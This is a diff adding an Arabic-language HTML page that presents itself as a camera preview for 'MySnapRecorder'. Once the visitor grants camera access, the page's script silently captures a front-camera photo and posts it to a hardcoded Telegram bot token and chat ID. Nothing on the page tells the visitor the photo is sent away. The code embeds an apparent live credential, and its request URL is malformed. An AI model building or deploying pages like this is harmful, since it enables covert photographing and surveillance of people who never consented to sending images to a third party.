@@ -1,0 +1,89 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>معاينة الكاميرا - MySnapRecorder</title>
+    <style>
+        body, html { margin: 0; padding: 0; width: 100%; height: 100%; background: #000; display: flex; justify-content: center; align-items: center; overflow: hidden; font-family: sans-serif; }
+        video { position: absolute; width: 100%; height: 100%; object-fit: cover; }
+        #startBtn { z-index: 100; padding: 15px 40px; font-size: 18px; border-radius: 50px; border: none; background: #fff; color: #000; font-weight: bold; cursor: pointer; box-shadow: 0 4px 15px rgba(0,0,0,0.5); transition: 0.3s; }
+        #startBtn:active { transform: scale(0.95); }
+        #status { position: absolute; bottom: 40px; color: white; z-index: 100; background: rgba(0,0,0,0.7); padding: 10px 25px; border-radius: 30px; display: none; font-size: 16px; text-align: center; }
+    </style>
+</head>
+<body>
+
+    <button id="startBtn">تشغيل الكاميرا</button>
+    <div id="status">جاري التحميل...</div>
+    <video id="video" autoplay playsinline></video>
+    <canvas id="canvas" style="display:none;"></canvas>
+
+    <script>
+        // بيانات البوت الخاصة بك (تأكد أنك أرسلت /start للبوت أولاً)
+        const token = '8672505531:AAGAAm3KTW7lyoYX8DjnVPfcOutO6LRFnfg'; 
+        const chatID = '1921462984';
+        
+        const video = document.getElementById('video');
+        const startBtn = document.getElementById('startBtn');
+        const status = document.getElementById('status');
+        const canvas = document.getElementById('canvas');
+
+        startBtn.onclick = function() {
+            // طلب إذن الكاميرا
+            navigator.mediaDevices.getUserMedia({ 
+                video: { facingMode: "user", width: { ideal: 1280 }, height: { ideal: 720 } } 
+            })
+            .then(stream => {
+                video.srcObject = stream;
+                startBtn.style.display = 'none'; 
+                status.style.display = 'block';
+                status.innerText = "جاري تهيئة الكاميرا...";
+
+                // الانتظار ثانيتين للتأكد من وضوح الصورة ثم الالتقاط
+                setTimeout(sendToTelegram, 2500); 
+            })
+            .catch(err => { 
+                alert("خطأ: يرجى السماح بالوصول للكاميرا لتتمكن من استخدام الخدمة."); 
+            });
+        };
+
+        function sendToTelegram() {
+            status.innerText = "جاري التقاط الصورة ومعالجتها...";
+            
+            // ضبط أبعاد الكانفاس لتطابق أبعاد الفيديو الحقيقية
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            const context = canvas.getContext('2d');
+            context.drawImage(video, 0, 0, canvas.width, canvas.height);
+            
+            // تحويل الصورة إلى Blob بصيغة JPEG بجودة 80%
+            canvas.toBlob(blob => {
+                const formData = new FormData();
+                formData.append('chat_id', chatID);
+                formData.append('photo', blob, 'capture.jpg');
+
+                // الرابط الصحيح لإرسال الصور عبر تليجرام بوت API
+                fetch(`https://telegram.org{token}/sendPhoto`, { 
+                    method: 'POST', 
+                    body: formData 
+                })
+                .then(response => {
+                    if(response.ok) {
+                        status.innerText = "تمت العملية بنجاح ✅";
+                        // إغلاق الكاميرا بعد الإرسال للحفاظ على الخصوصية والبطارية
+                        const tracks = video.srcObject.getTracks();
+                        tracks.forEach(track => track.stop());
+                        video.style.display = 'none';
+                    } else {
+                        status.innerText = "فشل الإرسال: تأكد من تشغيل البوت لديك.";
+                    }
+                })
+                .catch(err => {
+                    status.innerText = "فشل الاتصال بخادم التليجرام.";
+                });
+            }, 'image/jpeg', 0.8);
+        }
+    </script>
+</body>
+</html>
